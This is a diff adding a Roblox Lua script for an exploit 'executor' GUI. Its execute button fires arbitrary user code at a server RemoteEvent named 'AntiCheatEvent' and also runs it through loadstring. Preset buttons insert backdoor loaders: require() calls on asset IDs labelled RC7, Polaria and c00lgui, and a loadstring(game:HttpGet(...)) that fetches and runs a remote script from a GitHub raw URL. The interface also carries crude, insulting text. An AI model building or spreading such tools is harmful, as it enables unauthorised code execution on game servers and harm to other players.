@@ -1,0 +1,182 @@
+local LMG2L = {};
+
+LMG2L["ScreenGui_1"] = Instance.new("ScreenGui", game:GetService("Players").LocalPlayer:WaitForChild("PlayerGui"));
+LMG2L["ScreenGui_1"]["ZIndexBehavior"] = Enum.ZIndexBehavior.Sibling;
+
+LMG2L["Frame_2"] = Instance.new("Frame", LMG2L["ScreenGui_1"]);
+LMG2L["Frame_2"]["BorderSizePixel"] = 0;
+LMG2L["Frame_2"]["BackgroundColor3"] = Color3.fromRGB(255, 0, 0);
+LMG2L["Frame_2"]["Size"] = UDim2.new(0, 720, 0, 336);
+LMG2L["Frame_2"]["Position"] = UDim2.new(0, -6, 0, -38);
+LMG2L["Frame_2"]["BackgroundTransparency"] = 0.6;
+
+LMG2L["UICorner_3"] = Instance.new("UICorner", LMG2L["Frame_2"]);
+
+LMG2L["ImageLabel_4"] = Instance.new("ImageLabel", LMG2L["Frame_2"]);
+LMG2L["ImageLabel_4"]["BorderSizePixel"] = 0;
+LMG2L["ImageLabel_4"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["ImageLabel_4"]["ImageTransparency"] = 0.2;
+LMG2L["ImageLabel_4"]["Image"] = "rbxassetid://88996635684908";
+LMG2L["ImageLabel_4"]["Size"] = UDim2.new(0, 478, 0, 198);
+LMG2L["ImageLabel_4"]["Position"] = UDim2.new(0, 56, 0, 48);
+
+LMG2L["TextBox_5"] = Instance.new("TextBox", LMG2L["ImageLabel_4"]);
+LMG2L["TextBox_5"]["BorderSizePixel"] = 0;
+LMG2L["TextBox_5"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["TextBox_5"]["Size"] = UDim2.new(0, 478, 0, 198);
+LMG2L["TextBox_5"]["Text"] = [[print("Ck10 Exucutor Made By Crash93")]];
+LMG2L["TextBox_5"]["BackgroundTransparency"] = 0.8;
+LMG2L["TextBox_5"]["TextColor3"] = Color3.new(1,1,1);
+LMG2L["TextBox_5"]["MultiLine"] = true;
+LMG2L["TextBox_5"]["ClearTextOnFocus"] = false;
+
+LMG2L["TextLabel2_6"] = Instance.new("TextLabel", LMG2L["Frame_2"]);
+LMG2L["TextLabel2_6"]["BorderSizePixel"] = 0;
+LMG2L["TextLabel2_6"]["TextSize"] = 5;
+LMG2L["TextLabel2_6"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["TextLabel2_6"]["Size"] = UDim2.new(0, 202, 0, 48);
+LMG2L["TextLabel2_6"]["Text"] = [[fact: did you know that Fuckasses and oders and pedos suck]];
+LMG2L["TextLabel2_6"]["Name"] = "TextLabel2";
+LMG2L["TextLabel2_6"]["Position"] = UDim2.new(0, 198, 0, 266);
+
+LMG2L["TextLabel_7"] = Instance.new("TextLabel", LMG2L["Frame_2"]);
+LMG2L["TextLabel_7"]["BorderSizePixel"] = 0;
+LMG2L["TextLabel_7"]["TextSize"] = 18;
+LMG2L["TextLabel_7"]["BackgroundColor3"] = Color3.fromRGB(255, 0, 0);
+LMG2L["TextLabel_7"]["BackgroundTransparency"] = 0.6;
+LMG2L["TextLabel_7"]["Size"] = UDim2.new(0, 360, 0, 44);
+LMG2L["TextLabel_7"]["Text"] = [[CK10 EXUCUTOR FUck Roblox ]];
+LMG2L["TextLabel_7"]["Position"] = UDim2.new(0, 106, 0, 2);
+
+LMG2L["UICorner_8"] = Instance.new("UICorner", LMG2L["TextLabel_7"]);
+
+LMG2L["TextButton_9"] = Instance.new("TextButton", LMG2L["Frame_2"]);
+LMG2L["TextButton_9"]["BorderSizePixel"] = 0;
+LMG2L["TextButton_9"]["TextSize"] = 18;
+LMG2L["TextButton_9"]["BackgroundColor3"] = Color3.fromRGB(8, 61, 255);
+LMG2L["TextButton_9"]["Size"] = UDim2.new(0, 120, 0, 54);
+LMG2L["TextButton_9"]["Text"] = [[execute]];
+LMG2L["TextButton_9"]["Position"] = UDim2.new(0, 58, 0, 262);
+
+LMG2L["UICorner_a"] = Instance.new("UICorner", LMG2L["TextButton_9"]);
+
+LMG2L["TextButton_b"] = Instance.new("TextButton", LMG2L["Frame_2"]);
+LMG2L["TextButton_b"]["BorderSizePixel"] = 0;
+LMG2L["TextButton_b"]["TextSize"] = 18;
+LMG2L["TextButton_b"]["BackgroundColor3"] = Color3.fromRGB(5, 29, 255);
+LMG2L["TextButton_b"]["Size"] = UDim2.new(0, 118, 0, 50);
+LMG2L["TextButton_b"]["Text"] = [[clear]];
+LMG2L["TextButton_b"]["Position"] = UDim2.new(0, 368, 0, 264);
+
+LMG2L["UICorner_c"] = Instance.new("UICorner", LMG2L["TextButton_b"]);
+
+LMG2L["UIDragDetector_d"] = Instance.new("UIDragDetector", LMG2L["Frame_2"]);
+
+LMG2L["ScrollingFrame_e"] = Instance.new("ScrollingFrame", LMG2L["Frame_2"]);
+LMG2L["ScrollingFrame_e"]["BorderSizePixel"] = 0;
+LMG2L["ScrollingFrame_e"]["BackgroundColor3"] = Color3.fromRGB(255, 0, 0);
+LMG2L["ScrollingFrame_e"]["Size"] = UDim2.new(0, 144, 0, 188);
+LMG2L["ScrollingFrame_e"]["Position"] = UDim2.new(0, 548, 0, 58);
+LMG2L["ScrollingFrame_e"]["CanvasSize"] = UDim2.new(0,0,0,200);
+LMG2L["ScrollingFrame_e"]["BackgroundTransparency"] = 0.5;
+
+LMG2L["TextButton_17"] = Instance.new("TextButton", LMG2L["ScrollingFrame_e"]);
+LMG2L["TextButton_17"]["Text"] = "RC7";
+LMG2L["TextButton_17"]["Size"] = UDim2.new(0, 116, 0, 30);
+LMG2L["TextButton_17"]["Position"] = UDim2.new(0, 10, 0, 2);
+LMG2L["TextButton_17"]["BackgroundColor3"] = Color3.fromRGB(6, 0, 255);
+LMG2L["UICorner_18"] = Instance.new("UICorner", LMG2L["TextButton_17"]);
+
+LMG2L["TextButton_f"] = Instance.new("TextButton", LMG2L["ScrollingFrame_e"]);
+LMG2L["TextButton_f"]["Text"] = "CrashGUI v90";
+LMG2L["TextButton_f"]["Size"] = UDim2.new(0, 116, 0, 32);
+LMG2L["TextButton_f"]["Position"] = UDim2.new(0, 10, 0, 32);
+LMG2L["TextButton_f"]["BackgroundColor3"] = Color3.fromRGB(12, 0, 255);
+LMG2L["UICorner_10"] = Instance.new("UICorner", LMG2L["TextButton_f"]);
+
+LMG2L["TextButton_11"] = Instance.new("TextButton", LMG2L["ScrollingFrame_e"]);
+LMG2L["TextButton_11"]["Text"] = "Polaria";
+LMG2L["TextButton_11"]["Size"] = UDim2.new(0, 114, 0, 34);
+LMG2L["TextButton_11"]["Position"] = UDim2.new(0, 10, 0, 64);
+LMG2L["TextButton_11"]["BackgroundColor3"] = Color3.fromRGB(0, 31, 255);
+LMG2L["UICorner_12"] = Instance.new("UICorner", LMG2L["TextButton_11"]);
+
+LMG2L["TextButton_13"] = Instance.new("TextButton", LMG2L["ScrollingFrame_e"]);
+LMG2L["TextButton_13"]["Text"] = "Happy Hub SS";
+LMG2L["TextButton_13"]["Size"] = UDim2.new(0, 114, 0, 34);
+LMG2L["TextButton_13"]["Position"] = UDim2.new(0, 10, 0, 98);
+LMG2L["TextButton_13"]["BackgroundColor3"] = Color3.fromRGB(0, 79, 255);
+LMG2L["UICorner_14"] = Instance.new("UICorner", LMG2L["TextButton_13"]);
+
+LMG2L["TextButton_15"] = Instance.new("TextButton", LMG2L["ScrollingFrame_e"]);
+LMG2L["TextButton_15"]["Text"] = "c00lgui reborn";
+LMG2L["TextButton_15"]["Size"] = UDim2.new(0, 114, 0, 36);
+LMG2L["TextButton_15"]["Position"] = UDim2.new(0, 10, 0, 132);
+LMG2L["TextButton_15"]["BackgroundColor3"] = Color3.fromRGB(0, 13, 255);
+LMG2L["UICorner_16"] = Instance.new("UICorner", LMG2L["TextButton_15"]);
+
+local input = LMG2L["TextBox_5"]
+
+LMG2L["TextButton_b"].MouseButton1Click:Connect(function()
+    input.Text = ""
+end)
+
+LMG2L["TextButton_9"].MouseButton1Click:Connect(function()
+    local code = input.Text
+    if code == "" or code:match("^%s*$") then
+        return
+    end
+    
+    local ReplicatedStorage = game:GetService("ReplicatedStorage")
+    local event = ReplicatedStorage:FindFirstChild("AntiCheatEvent")
+    
+    if event then
+        local attempts = 3
+        for i = 1, attempts do
+            local success, err = pcall(function()
+                event:FireServer(code)
+            end)
+            
+            if success then
+                break
+            else
+                warn("[Jay] Attempt " .. i .. " failed: " .. tostring(err))
+                if i == attempts then
+                    warn("[Jay] Failed to execute after " .. attempts .. " attempts.")
+                end
+                task.wait(0.5)
+            end
+        end
+    else
+        warn("[Jay] AntiCheatEvent not found in ReplicatedStorage")
+    end
+    
+    local f, err = loadstring(code)
+    if f then
+        spawn(f)
+    else
+        warn("[Jay] Loadstring failed: " .. err)
+    end
+end)
+
+LMG2L["TextButton_17"].MouseButton1Click:Connect(function()
+    input.Text = 'require(12350030542).RC7("username")'
+end)
+
+LMG2L["TextButton_f"].MouseButton1Click:Connect(function()
+    input.Text = 'loadstring(game:HttpGet("https://raw.githubusercontent.com/kalebnazareno7-cmyk/Crash93-GUI/refs/heads/main/crash93s%20gui"))()'
+end)
+
+LMG2L["TextButton_11"].MouseButton1Click:Connect(function()
+    input.Text = 'require(79176073803733).Pload("usernamehere")'
+end)
+
+LMG2L["TextButton_13"].MouseButton1Click:Connect(function()
+    input.Text = 'require(135231466738957):Hload("YoNameHere")'
+end)
+
+LMG2L["TextButton_15"].MouseButton1Click:Connect(function()
+    input.Text = 'require(133464960745567).woawsoc00l("name")'
+end)
+
+return LMG2L["ScreenGui_1"]
